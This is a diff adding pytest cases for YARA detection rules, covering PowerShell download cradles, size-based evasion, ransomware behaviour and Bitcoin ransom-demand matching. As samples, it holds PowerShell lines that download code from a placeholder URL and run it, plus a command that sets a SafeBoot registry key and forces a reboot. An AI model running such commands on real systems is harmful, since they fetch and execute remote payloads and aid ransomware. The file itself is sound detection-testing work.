@@ -9,6 +9,8 @@ from pathlib import Path
 import pytest
 
 from detectors.yara_engine import YARA_AVAILABLE, YaraEngine
+from tests.b1_examples import HARMFUL
+from tests.test_yara_encryptor_rules import CASES as ENCRYPTORS
 
 pytestmark = pytest.mark.skipif(not YARA_AVAILABLE, reason="yara-python not installed")
 RULES = Path(__file__).resolve().parent.parent / "rules"
@@ -145,6 +147,43 @@ def test_letters_of_a_picture_are_no_action_of_a_pdf(engine, tmp_path, text):
     assert "PDF_AutoLaunch_Action" not in _rules(engine, tmp_path, b"%PDF-1.6\n" + text)
 
 
+WORDS = "DownloadString DownloadData Invoke-WebRequest FromBase64String DownloadFile powershell"
+COMMANDS = [
+    f"powershell -w hidden -c \"$a=(New-Object Net.WebClient).DownloadString({URL});&([scriptblock]::Create($a))\"",
+    f"powershell -c \"(New-Object Net.WebClient).DownloadString({URL})|iex\"",
+    f"powershell (New-Object Net.WebClient).DownloadFile({URL},$p); Start-Process $p",
+    f"powershell (New-Object Net.WebClient).DownloadFile({URL},'a.exe')",
+]
+
+
+@pytest.mark.parametrize("command", COMMANDS, ids=["hidden", "iex", "start", "program"])
+@pytest.mark.parametrize("words", [
+    WORDS, WORDS + " -w hidden", WORDS + " iex", WORDS + " start-process", WORDS + " .exe'"],
+    ids=["downloads", "hidden", "iex", "start", "program"])
+def test_words_in_front_of_a_cradle_do_not_hide_it(engine, tmp_path, command, words):
+    """CR-117: 31 copies of the words in a comment were enough, only the first 30 were looked at."""
+    comment = "".join(f"# {w}\n" + "-" * 600 + "\n" for w in words.split(" ") * 31)
+    assert "PowerShell_Download_Cradle" in _rules(engine, tmp_path, (comment + command).encode())
+
+
+# CR-123: the size in KiB above which each of these rules did not look. Filler costs an attacker nothing.
+SIZES = {
+    "Internet_Shortcut_Remote_Payload": 64, "Search_MS_Remote_WebDAV_Location": 5120, "MSC_Console_Runs_Script_Or_Command": 10240,
+    "ClickFix_Paste_And_Run_Lure": 5120, "ESXi_VM_Shutdown_Before_Encryption": 20480, "Ransomware_Safe_Mode_Boot": 5120,
+    "Ransom_Note_Tor_Negotiation": 1024, "Data_Theft_Extortion_Note": 1024, "PowerShell_Recursive_File_Encryption": 2048,
+    "Python_Recursive_File_Encryption": 5120, "WSH_Script_File_Encryption": 2048,
+}
+SAMPLES = {**{rule: data for rule, _, data in HARMFUL}, **{rule: data for rule, (data, _) in {**CASES, **ENCRYPTORS}.items()},
+           "Ransomware_Safe_Mode_Boot": rb"reg add HKLM\SYSTEM\CurrentControlSet\Control\SafeBoot\Network\a /f & shutdown /r /t 0"}
+
+
+@pytest.mark.parametrize("rule", SIZES)
+def test_filler_does_not_switch_a_rule_off(engine, tmp_path, rule):
+    data = SAMPLES[rule] if isinstance(SAMPLES[rule], bytes) else SAMPLES[rule].encode()
+    assert rule in _rules(engine, tmp_path, data)
+    assert rule in _rules(engine, tmp_path, data + b"\n" + b"#" * 1024 * (SIZES[rule] + 1))
+
+
 def test_every_public_rule_has_a_test():
     names = {line.split()[1] for p in RULES.glob("*.yar")
              for line in p.read_text(encoding="utf-8").splitlines() if line.startswith("rule ")}
@@ -152,3 +191,53 @@ def test_every_public_rule_has_a_test():
     named = {n for n in names
              if any(n in t.read_text(encoding="utf-8") for t in tests.glob("test_*.py"))}
     assert names - named == set()
+
+
+@pytest.mark.parametrize("encoding", ["ascii", "utf-16-le"])
+@pytest.mark.parametrize("address,valid", [
+    ("1" + "a" * 39, False), ("1" + "a" * 33, False),
+    ("1BoatSLRHtKNngkdXEeobR76b53LETtpyT", True),
+    ("1BoatSLRHtKNngkdXEeobR76b53LETtpyX", False),
+    ("bc1qar0srrr7xfkvy5l643lydnw9re59gtzzwf5mdq", True),
+    ("bc1qar0srrr7xfkvy5l643lydnw9re59gtzzwf5mdx", False),
+    ("BC1QW508D6QEJXTDG4Y5R3ZARVARY0C5XW7KV8F3T4", True),
+], ids=["revision", "identifier", "legacy", "bad-legacy", "segwit", "bad-segwit", "uppercase"])
+def test_payment_requires_a_checksummed_address(engine, tmp_path, encoding, address, valid):
+    data = ("Send bitcoin to wallet " + address).encode(encoding)
+    assert ("Bitcoin_Address_With_Payment_Context" in _rules(engine, tmp_path, data)) is valid
+
+
+def test_separate_topics_are_not_one_demand(engine, tmp_path):
+    gap = b"other material " * 1500
+    text = gap.join([b"Your data is encrypted", b"Payment deadline", b"Decrypt using your key: "])
+    rule = "Crypto_Ransom_Extortion_Combo"
+    assert rule not in _rules(engine, tmp_path, text)
+    assert rule in _rules(engine, tmp_path, text + gap + CASES[rule][0])
+
+
+@pytest.mark.parametrize("data", [
+    b"PowerShell -EncodedCommand" + b" " * 3000 + b"FromBase64String",
+    rb"powershell /FromBase64String\('x'\)/ String.raw`(?:Invoke-Expression|iex|other)`",
+], ids=["separate-options", "pattern"])
+def test_command_names_in_reference_material(engine, tmp_path, data):
+    assert "PowerShell_Download_Cradle" not in _rules(engine, tmp_path, data)
+
+
+def test_sponsorship_and_payment_processors_are_not_a_demand(engine, tmp_path):
+    data = b"Send feedback. Sponsor this project via PayPal or Bitcoin: 1BoatSLRHtKNngkdXEeobR76b53LETtpyT"
+    assert "Bitcoin_Address_With_Payment_Context" not in _rules(engine, tmp_path, data)
+
+
+def test_a_fractional_payment_and_a_second_valid_candidate(engine, tmp_path):
+    payment = b"Send 0.2 bitcoin " + b"1" * 29 + b" or 1BoatSLRHtKNngkdXEeobR76b53LETtpyT"
+    assert "Bitcoin_Address_With_Payment_Context" in _rules(engine, tmp_path, payment)
+
+
+@pytest.mark.parametrize("ending,valid", [("zk5jj0", True), ("h2y7hd", False)])
+def test_version_one_payment_needs_bech32m(engine, tmp_path, ending, valid):
+    # BIP 350 test vectors, including a checksum from the wrong variant.
+    prefix = "bc1p0xlxvlhemja6c4dqv22uapctqupfhlxm9h8z3k2e72q4k9hcz7vq"
+    text = "Bitcoin wallet " + prefix + ending
+    result = engine.scan_file(str(tmp_path / "receipt"), data=text.encode())
+    assert ("Bitcoin_Address_With_Payment_Context" in {m.rule for m in result.matches}) is valid
+    assert prefix not in str(result.as_dict())
